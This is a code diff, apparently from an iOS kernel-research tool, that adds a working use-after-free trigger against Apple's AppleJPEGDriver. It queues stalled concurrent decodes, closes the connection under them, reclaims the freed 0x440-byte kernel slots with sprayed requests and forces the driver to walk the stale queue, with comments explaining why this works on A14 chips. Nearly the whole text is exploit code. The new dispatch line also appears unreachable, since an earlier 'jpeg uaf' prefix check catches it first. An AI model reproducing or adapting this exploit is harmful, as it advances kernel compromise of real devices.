@@ -2167,6 +2167,145 @@ NSString *ModJPEGSyncProbe(void) {
     return out;
 }
 
+// ---- the UAF with the stall we actually found ------------------------------
+// The stall hunt found the missing trigger: eight threads of concurrent SYNC
+// decodes on one connection produced max=120015 ms - a call that never
+// returned - with ok=0 and 11 errors out of 32.  So concurrent sync decodes
+// saturate the codec pool and the requests sit in the per-codec vector.
+//
+// That is exactly the state the bug needs:
+//   queue_io_gated pushes (req + 0x78) into the vector at driver self+192
+//   -> close the connection while they are queued
+//   -> the requests are freed but their nodes stay in the vector
+//   -> a later HW completion walks the stale queue: req2 = *(node + 8)
+// and on the A14 there is no MTE, so that read succeeds instead of faulting.
+//
+// Recipe: queue N sync decodes that hang, close the connection under them,
+// reclaim the freed 0x440 slots with fresh requests, then force HW activity.
+// Everything is logged to Documents/jpeguaf.log as it happens, because a panic
+// kills the streamed stdout but not the file.
+NSString *ModJPEGUAF2(void) {
+    NSMutableString *out = [NSMutableString string];
+    [@"" writeToFile:jpegUAFFile() atomically:YES
+             encoding:NSUTF8StringEncoding error:nil];
+
+    io_service_t svc = IOServiceGetMatchingService(kIOMainPortDefault,
+                        IOServiceNameMatching("AppleJPEGDriver"));
+    if (!svc) svc = IOServiceGetMatchingService(kIOMainPortDefault,
+                        IOServiceMatching("AppleJPEGDriver"));
+    if (!svc) { [out appendString:@"AppleJPEGDriver: service not found\n"]; return out; }
+
+    const uint32_t W = 2048, H = 2048;
+    UIGraphicsBeginImageContext(CGSizeMake(W, H));
+    [[UIColor redColor] setFill];
+    UIRectFill(CGRectMake(0, 0, W, H));
+    UIImage *im = UIGraphicsGetImageFromCurrentImageContext();
+    UIGraphicsEndImageContext();
+    NSData *jpeg = UIImageJPEGRepresentation(im, 0.9);
+    if (!jpeg) { [out appendString:@"JPEG generation failed\n"]; IOObjectRelease(svc); return out; }
+    IOSurfaceRef src = jpegMakeSrc(jpeg), dst = jpegMakeDst(W, H);
+    if (!src || !dst) {
+        [out appendFormat:@"surface creation failed\n"];
+        if (src) CFRelease(src);
+        if (dst) CFRelease(dst);
+        IOObjectRelease(svc);
+        return out;
+    }
+    uint32_t sID = IOSurfaceGetID(src), dID = IOSurfaceGetID(dst);
+    NSString *hdr = [NSString stringWithFormat:@"src=%u dst=%u jpeg=%lu B",
+                     sID, dID, (unsigned long)jpeg.length];
+    jpegUAFFlog(hdr); [out appendFormat:@"%@\n", hdr];
+
+    const int NT = 8, NI = 4;          // the combination that stalled
+    const int ROUNDS = 5;
+
+    for (int round = 0; round < ROUNDS; round++) {
+        NSString *rl = [NSString stringWithFormat:@"--- round %d ---", round];
+        jpegUAFFlog(rl); [out appendFormat:@"%@\n", rl];
+
+        // ---- victim: queue sync decodes that hang ----
+        io_connect_t victim = 0;
+        if (IOServiceOpen(svc, mach_task_self(), 0, &victim) != KERN_SUCCESS || !victim) {
+            jpegUAFFlog(@"victim open failed"); continue;
+        }
+        __block int hung = 0, returned = 0, errs = 0;
+        dispatch_group_t g = dispatch_group_create();
+        for (int t = 0; t < NT; t++) {
+            dispatch_group_async(g,
+                dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+                for (int i = 0; i < NI; i++) {
+                    JPEGIOStruct in, o; memset(&in, 0, sizeof in);
+                    in.sourceID = sID; in.destID = dID;
+                    in.width = W; in.height = H;
+                    in.outWidth = W; in.outHeight = H;
+                    in.subsampling = 3; in.inSize = (uint32_t)jpeg.length;
+                    in.outSize = W * H * 4;
+                    size_t os = sizeof o;
+                    kern_return_t kr = IOConnectCallStructMethod(victim, 1,
+                        &in, sizeof in, &o, &os);
+                    if (kr == KERN_SUCCESS) __sync_fetch_and_add(&returned, 1);
+                    else if (kr == 0xe00002c2 || kr == 0xe00002d1 ||
+                             kr == 0xe00002bc) __sync_fetch_and_add(&errs, 1);
+                    else __sync_fetch_and_add(&hung, 1);
+                }
+            });
+        }
+        // let them queue
+        usleep(3000000);
+        NSString *ql = [NSString stringWithFormat:
+            @"queued: returned=%d errs=%d other=%d (of %d)",
+            returned, errs, hung, NT * NI];
+        jpegUAFFlog(ql); [out appendFormat:@"%@\n", ql];
+
+        // ---- close under them: frees the requests, nodes stay queued ----
+        IOServiceClose(victim);
+        jpegUAFFlog(@"victim closed under the queued requests");
+        usleep(500000);
+
+        // ---- reclaim: fresh requests reuse the freed 0x440 slots ----
+        int reclaimed = 0;
+        for (int k = 0; k < 20; k++) {
+            io_connect_t rc = 0;
+            if (IOServiceOpen(svc, mach_task_self(), 0, &rc) != KERN_SUCCESS || !rc) continue;
+            for (int j = 0; j < 5; j++) {
+                if (jpegAsyncDecode(rc, sID, dID, W, H, 0x7A00 + j) == KERN_SUCCESS)
+                    reclaimed++;
+            }
+            IOServiceClose(rc);
+        }
+        NSString *rl2 = [NSString stringWithFormat:@"reclaimed=%d async requests", reclaimed];
+        jpegUAFFlog(rl2); [out appendFormat:@"%@\n", rl2];
+
+        // ---- force HW activity so the stale queue is walked ----
+        for (int k = 0; k < 4; k++) {
+            io_connect_t fc = 0;
+            if (IOServiceOpen(svc, mach_task_self(), 0, &fc) != KERN_SUCCESS || !fc) continue;
+            JPEGIOStruct in, o; memset(&in, 0, sizeof in);
+            in.sourceID = sID; in.destID = dID;
+            in.width = 64; in.height = 64; in.outWidth = 64; in.outHeight = 64;
+            in.subsampling = 3; in.inSize = 913; in.outSize = 64 * 64 * 4;
+            size_t os = sizeof o;
+            kern_return_t kr = IOConnectCallStructMethod(fc, 1, &in, sizeof in, &o, &os);
+            jpegUAFFlog([NSString stringWithFormat:@"force HW: kr=%#x", kr]);
+            IOServiceClose(fc);
+        }
+
+        // let the group finish (it will not, if calls are still hung)
+        dispatch_group_wait(g, dispatch_time(DISPATCH_TIME_NOW, 15 * NSEC_PER_SEC));
+        BOOL healthy = jpegHealth(svc);
+        NSString *hl = [NSString stringWithFormat:@"driver %@",
+                        healthy ? @"OK" : @"BROKEN"];
+        jpegUAFFlog(hl); [out appendFormat:@"%@\n", hl];
+        if (!healthy) break;
+    }
+
+    IOObjectRelease(svc);
+    CFRelease(src); CFRelease(dst);
+    NSString *fin = [NSString stringWithFormat:@"uaf2 done, log: %@", jpegUAFFile()];
+    jpegUAFFlog(fin); [out appendFormat:@"%@\n", fin];
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -2218,6 +2357,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"jpeg uaf"])           return ModJPEGUAF();
     if ([name hasPrefix:@"jpeg sync"])          return ModJPEGSyncProbe();
     if ([name hasPrefix:@"jpeg stall"])         return ModJPEGStallHunt();
+    if ([name hasPrefix:@"jpeg uaf2"])          return ModJPEGUAF2();
     if ([name hasPrefix:@"app group"])              return ModAppGroupDiag();
     return nil;
 }
